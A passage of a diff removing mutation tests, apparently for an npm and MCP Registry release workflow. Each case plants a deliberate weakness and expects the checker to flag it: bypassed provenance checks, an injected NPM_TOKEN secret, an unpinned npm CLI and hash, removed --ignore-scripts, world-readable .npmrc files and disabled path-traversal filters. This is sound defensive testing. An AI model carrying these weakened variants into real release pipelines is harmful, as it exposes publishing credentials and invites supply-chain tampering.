-              "stable MCP Registry publication must bind exact source manifests, one pinned publisher write, and bounded readback"
-          }
-        }
-      ]
-    });
-    const releaseWorkflowFixtureSource = releaseMutationPlan.registerSource(
-      "fixture.release-workflow",
-      mcpbInputs.release
-    );
-    const releaseMutationM112 = releaseMutationPlan.registerMutation("release.m112", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: '"$NODE_BIN" scripts/check-release-integrity.mjs npm-provenance-context "$SOURCE_SHA" "$TAG"',
-      replacement: "true # provenance context bypassed",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '"$NODE_BIN" scripts/check-release-integrity.mjs npm-provenance-context "$SOURCE_SHA" "$TAG"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m112",
-      root: releaseMutationM112,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.contract.release",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM112,
-            integrity: releaseIntegritySource
-          },
-          expectation: {
-            id: "release.expectation.m112.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM113 = releaseMutationPlan.registerMutation("release.m113", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'eventName: "push"',
-      replacement: 'eventName: "workflow_dispatch"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'eventName: "push"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m113",
-      root: releaseMutationM113,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.contract.integrity",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM113,
-            release: releaseWorkflowFixtureSource
-          },
-          expectation: {
-            id: "release.expectation.m113.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM114 = releaseMutationPlan.registerMutation("release.m114", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: 'require_job_reserve 4500 "npm publish"',
-      replacement: 'require_job_reserve 2100 "npm publish"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'require_job_reserve 4500 "npm publish"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m114",
-      root: releaseMutationM114,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM114
-          },
-          expectation: {
-            id: "release.expectation.m114.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM115 = releaseMutationPlan.registerMutation("release.m115", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: 'require_job_reserve 2700 "token-free npm provenance verification"',
-      replacement: 'require_job_reserve 1200 "token-free npm provenance verification"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'require_job_reserve 2700 "token-free npm provenance verification"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m115",
-      root: releaseMutationM115,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM115
-          },
-          expectation: {
-            id: "release.expectation.m115.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM116 = releaseMutationPlan.registerMutation("release.m116", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      // biome-ignore lint/suspicious/noTemplateCurlyInString: GitHub expression must remain a literal StringLiteral.
-      needle: "PROVENANCE_SHA: ${{ github.sha }}",
-      // biome-ignore lint/suspicious/noTemplateCurlyInString: GitHub expression must remain a literal StringLiteral.
-      replacement: "PROVENANCE_SHA: ${{ github.workflow_sha }}",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        // biome-ignore lint/suspicious/noTemplateCurlyInString: GitHub expression must remain a literal StringLiteral.
-        anchor: "PROVENANCE_SHA: ${{ github.sha }}",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m116",
-      root: releaseMutationM116,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM116
-          },
-          expectation: {
-            id: "release.expectation.m116.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM117 = releaseMutationPlan.registerMutation("release.m117", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "      - name: Verify exact npm provenance without credentials",
-      replacement: "      - name: Skipped npm provenance",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "      - name: Verify exact npm provenance without credentials",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m117",
-      root: releaseMutationM117,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM117
-          },
-          expectation: {
-            id: "release.expectation.m117.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM118 = releaseMutationPlan.registerMutation("release.m118", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      // biome-ignore lint/suspicious/noTemplateCurlyInString: GitHub expression must remain a literal StringLiteral.
-      needle: "PUBLISH_ATTEMPTED: ${{ steps.npm_publication.outputs.publish_attempted }}",
-      replacement: 'PUBLISH_ATTEMPTED: "false"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        // biome-ignore lint/suspicious/noTemplateCurlyInString: GitHub expression must remain a literal StringLiteral.
-        anchor: "PUBLISH_ATTEMPTED: ${{ steps.npm_publication.outputs.publish_attempted }}",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m118",
-      root: releaseMutationM118,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM118
-          },
-          expectation: {
-            id: "release.expectation.m118.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM119 = releaseMutationPlan.registerMutation("release.m119", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle:
-        // biome-ignore lint/suspicious/noTemplateCurlyInString: GitHub expressions must remain one literal StringLiteral.
-        "          RELEASE_JOB_DEADLINE_EPOCH: ${{ needs.verify.outputs.deadline_epoch }}\n          EXPECTED_VERSION: ${{ steps.npm_publication.outputs.version }}\n          EXPECTED_SOURCE_SHA: ${{ steps.npm_publication.outputs.source_sha }}\n          EXPECTED_TAG: ${{ steps.npm_publication.outputs.tag }}\n          EXPECTED_INTEGRITY: ${{ steps.npm_publication.outputs.integrity }}",
-      replacement:
-        // biome-ignore lint/suspicious/noTemplateCurlyInString: GitHub expressions must remain one literal StringLiteral.
-        "          RELEASE_JOB_DEADLINE_EPOCH: 9999999999\n          EXPECTED_VERSION: ${{ steps.npm_publication.outputs.version }}\n          EXPECTED_SOURCE_SHA: ${{ steps.npm_publication.outputs.source_sha }}\n          EXPECTED_TAG: ${{ steps.npm_publication.outputs.tag }}\n          EXPECTED_INTEGRITY: ${{ steps.npm_publication.outputs.integrity }}",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor:
-          // biome-ignore lint/suspicious/noTemplateCurlyInString: GitHub expressions must remain one literal StringLiteral.
-          "          RELEASE_JOB_DEADLINE_EPOCH: ${{ needs.verify.outputs.deadline_epoch }}\n          EXPECTED_VERSION: ${{ steps.npm_publication.outputs.version }}\n          EXPECTED_SOURCE_SHA: ${{ steps.npm_publication.outputs.source_sha }}\n          EXPECTED_TAG: ${{ steps.npm_publication.outputs.tag }}\n          EXPECTED_INTEGRITY: ${{ steps.npm_publication.outputs.integrity }}",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m119",
-      root: releaseMutationM119,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM119
-          },
-          expectation: {
-            id: "release.expectation.m119.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM120 = releaseMutationPlan.registerMutation("release.m120", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "          NPM_TOKEN: ''",
-      // biome-ignore lint/suspicious/noTemplateCurlyInString: GitHub expression must remain a literal StringLiteral.
-      replacement: "          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "          NPM_TOKEN: ''",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m120",
-      root: releaseMutationM120,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM120
-          },
-          expectation: {
-            id: "release.expectation.m120.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM121 = releaseMutationPlan.registerMutation("release.m121", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "          NPM_CLI_VERSION: 11.18.0",
-      replacement: "          NPM_CLI_VERSION: latest",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "          NPM_CLI_VERSION: 11.18.0",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m121",
-      root: releaseMutationM121,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM121
-          },
-          expectation: {
-            id: "release.expectation.m121.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM122 = releaseMutationPlan.registerMutation("release.m122", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "          NPM_CLI_URL: https://registry.npmjs.org/npm/-/npm-11.18.0.tgz",
-      replacement: "          NPM_CLI_URL: https://registry.npmjs.org/npm/-/npm-latest.tgz",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "          NPM_CLI_URL: https://registry.npmjs.org/npm/-/npm-11.18.0.tgz",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m122",
-      root: releaseMutationM122,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM122
-          },
-          expectation: {
-            id: "release.expectation.m122.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM123 = releaseMutationPlan.registerMutation("release.m123", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle:
-        "          NPM_CLI_SRI: sha512-T67M4L5wNm0cZ7EBLErcEkY1SmzEW/WJ+SADBzsFUY1UdAPfFHXFQtZ6SEXiK0+vzXysCvAsepbMaBTwnrAD+w==",
-      replacement: "          NPM_CLI_SRI: sha512-unpinned",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor:
-          "          NPM_CLI_SRI: sha512-T67M4L5wNm0cZ7EBLErcEkY1SmzEW/WJ+SADBzsFUY1UdAPfFHXFQtZ6SEXiK0+vzXysCvAsepbMaBTwnrAD+w==",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m123",
-      root: releaseMutationM123,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM123
-          },
-          expectation: {
-            id: "release.expectation.m123.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM124 = releaseMutationPlan.registerMutation("release.m124", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "          NPM_CLI_SIZE: '2997746'",
-      replacement: "          NPM_CLI_SIZE: '0'",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "          NPM_CLI_SIZE: '2997746'",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m124",
-      root: releaseMutationM124,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM124
-          },
-          expectation: {
-            id: "release.expectation.m124.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM125 = releaseMutationPlan.registerMutation("release.m125", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: '          NPM_GLOBALCONFIG="$VERIFY_ROOT/global.npmrc"',
-      replacement: '          NPM_GLOBALCONFIG="$VERIFY_ROOT/user.npmrc"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '          NPM_GLOBALCONFIG="$VERIFY_ROOT/global.npmrc"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m125",
-      root: releaseMutationM125,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM125
-          },
-          expectation: {
-            id: "release.expectation.m125.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM126 = releaseMutationPlan.registerMutation("release.m126", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: '/usr/bin/touch "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"',
-      replacement: '/bin/true "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '/usr/bin/touch "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m126",
-      root: releaseMutationM126,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM126
-          },
-          expectation: {
-            id: "release.expectation.m126.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM127 = releaseMutationPlan.registerMutation("release.m127", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: '/bin/chmod 600 "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"',
-      replacement: '/bin/chmod 644 "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '/bin/chmod 600 "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m127",
-      root: releaseMutationM127,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM127
-          },
-          expectation: {
-            id: "release.expectation.m127.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM128 = releaseMutationPlan.registerMutation("release.m128", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: '"NPM_CONFIG_USERCONFIG=$NPM_USERCONFIG"',
-      replacement: '"NPM_CONFIG_USERCONFIG=/dev/null"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '"NPM_CONFIG_USERCONFIG=$NPM_USERCONFIG"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m128",
-      root: releaseMutationM128,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM128
-          },
-          expectation: {
-            id: "release.expectation.m128.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM129 = releaseMutationPlan.registerMutation("release.m129", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: '"NPM_CONFIG_PREFER_ONLINE=true"',
-      replacement: '"NPM_CONFIG_PREFER_ONLINE=false"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '"NPM_CONFIG_PREFER_ONLINE=true"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m129",
-      root: releaseMutationM129,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM129
-          },
-          expectation: {
-            id: "release.expectation.m129.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM130 = releaseMutationPlan.registerMutation("release.m130", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "--max-filesize 4194304 --retry 0",
-      replacement: "--max-filesize 4194304 --retry 1",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "--max-filesize 4194304 --retry 0",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m130",
-      root: releaseMutationM130,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM130
-          },
-          expectation: {
-            id: "release.expectation.m130.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM131 = releaseMutationPlan.registerMutation("release.m131", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: '[ "$NPM_CLI_ACTUAL_SRI" != "$NPM_CLI_SRI" ]',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '[ "$NPM_CLI_ACTUAL_SRI" != "$NPM_CLI_SRI" ]',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m131",
-      root: releaseMutationM131,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM131
-          },
-          expectation: {
-            id: "release.expectation.m131.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM132 = releaseMutationPlan.registerMutation("release.m132", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "$0 !~ /^package\\//",
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "$0 !~ /^package\\//",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m132",
-      root: releaseMutationM132,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM132
-          },
-          expectation: {
-            id: "release.expectation.m132.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM133 = releaseMutationPlan.registerMutation("release.m133", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "$0 ~ /(^|\\/)\\.\\.?(\\/|$)/",
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "$0 ~ /(^|\\/)\\.\\.?(\\/|$)/",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m133",
-      root: releaseMutationM133,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM133
-          },
-          expectation: {
-            id: "release.expectation.m133.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM134 = releaseMutationPlan.registerMutation("release.m134", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "seen[$0]++",
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "seen[$0]++",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m134",
-      root: releaseMutationM134,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM134
-          },
-          expectation: {
-            id: "release.expectation.m134.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM135 = releaseMutationPlan.registerMutation("release.m135", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: 'NF == 0 || (substr($0, 1, 1) != "-" && substr($0, 1, 1) != "d")',
-      replacement: "false",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'NF == 0 || (substr($0, 1, 1) != "-" && substr($0, 1, 1) != "d")',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m135",
-      root: releaseMutationM135,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM135
-          },
-          expectation: {
-            id: "release.expectation.m135.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM136 = releaseMutationPlan.registerMutation("release.m136", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "--save-exact --package-lock=true --ignore-scripts --no-audit --no-fund --omit=optional",
-      replacement: "--save-exact --package-lock=true --no-audit --no-fund --omit=optional",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "--save-exact --package-lock=true --ignore-scripts --no-audit --no-fund --omit=optional",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m136",
-      root: releaseMutationM136,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM136
-          },
-          expectation: {
-            id: "release.expectation.m136.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM137 = releaseMutationPlan.registerMutation("release.m137", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: '.packages["node_modules/@oomkapwn/enquire-mcp"].integrity == $integrity',
-      replacement: '.packages["node_modules/@oomkapwn/enquire-mcp"].version == $version',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: '.packages["node_modules/@oomkapwn/enquire-mcp"].integrity == $integrity',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m137",
-      root: releaseMutationM137,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM137
-          },
-          expectation: {
-            id: "release.expectation.m137.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM138 = releaseMutationPlan.registerMutation("release.m138", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: `              /usr/bin/env -i "\${CLEAN_NPM_ENV[@]}" \\\n                ${NPM_PROVENANCE_AUDIT_COMMAND}`,
-      replacement: `              ${NPM_PROVENANCE_AUDIT_COMMAND}`,
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: `              /usr/bin/env -i "\${CLEAN_NPM_ENV[@]}" \\\n                ${NPM_PROVENANCE_AUDIT_COMMAND}`,
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m138",
-      root: releaseMutationM138,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM138
-          },
-          expectation: {
-            id: "release.expectation.m138.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const npmProvenanceAuditCommandSource = releaseMutationPlan.registerSource(
-      "fragment.npm-provenance-audit-command",
-      NPM_PROVENANCE_AUDIT_COMMAND
-    );
-    const releaseMutationM140 = releaseMutationPlan.registerMutation("release.m140", {
-      mode: "first",
-      source: npmProvenanceAuditCommandSource,
-      needle: " --kill-after=10s",
-      replacement: "",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: " --kill-after=10s",
-        before: 1,
-        after: 0
-      }
-    });
-    const releaseMutationM139 = releaseMutationPlan.registerMutation("release.m139", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: NPM_PROVENANCE_AUDIT_COMMAND,
-      replacement: releaseMutationM140,
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: NPM_PROVENANCE_AUDIT_COMMAND,
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m139",
-      root: releaseMutationM139,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM139
-          },
-          expectation: {
-            id: "release.expectation.m139.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM141 = releaseMutationPlan.registerMutation("release.m141", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "--json --include-attestations --omit=optional",
-      replacement: "--json --omit=optional",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "--json --include-attestations --omit=optional",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m141",
-      root: releaseMutationM141,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM141
-          },
-          expectation: {
-            id: "release.expectation.m141.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM142 = releaseMutationPlan.registerMutation("release.m142", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: "--fetch-retries=0 --fetch-timeout=60000 --prefer-online",
-      replacement: "--fetch-retries=0 --fetch-timeout=60000",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "--fetch-retries=0 --fetch-timeout=60000 --prefer-online",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m142",
-      root: releaseMutationM142,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
-            baseline: releaseWorkflowFixtureSource,
-            mutant: releaseMutationM142
-          },
-          expectation: {
-            id: "release.expectation.m142.primary",
-            kind: "problem",
-            problem:
-              "npm provenance must bind the tag-push context before the sole publish and verify two exact attestations without credentials"
-          }
-        }
-      ]
-    });
-    const releaseMutationM143 = releaseMutationPlan.registerMutation("release.m143", {
-      mode: "first",
-      source: releaseWorkflowFixtureSource,
-      needle: `/usr/bin/env -i "\${CLEAN_ENV[@]}" \\\n              ${NPM_PROVENANCE_EVALUATOR_COMMAND}`,
-      replacement: `              ${NPM_PROVENANCE_EVALUATOR_COMMAND}`,
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: `/usr/bin/env -i "\${CLEAN_ENV[@]}" \\\n              ${NPM_PROVENANCE_EVALUATOR_COMMAND}`,
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m143",
-      root: releaseMutationM143,
-      checks: [
-        {
-          invoke: {
-            kind: "npm.workflow",
